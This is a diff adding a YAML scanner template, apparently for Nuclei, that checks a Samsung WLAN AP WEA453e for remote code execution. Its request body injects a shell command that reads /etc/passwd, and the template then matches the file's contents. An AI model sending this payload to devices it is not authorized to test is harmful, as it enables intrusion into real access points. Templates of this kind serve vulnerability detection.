@@ -1,0 +1,25 @@
+id: samsung-wlan-ap-rce
+info:
+  name: Samsung WLAN AP WEA453e - Remote Code Execution
+  severity: critical
+  tags:
+  - xss
+  - samsung
+  - rce
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/(download)/tmp/poc.txt'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+    - bin:.*:1:1
+  - type: status
+    status:
+    - 200
+  body: command1=shell%3Acat /etc/passwd|dd of=/tmp/poc.txt
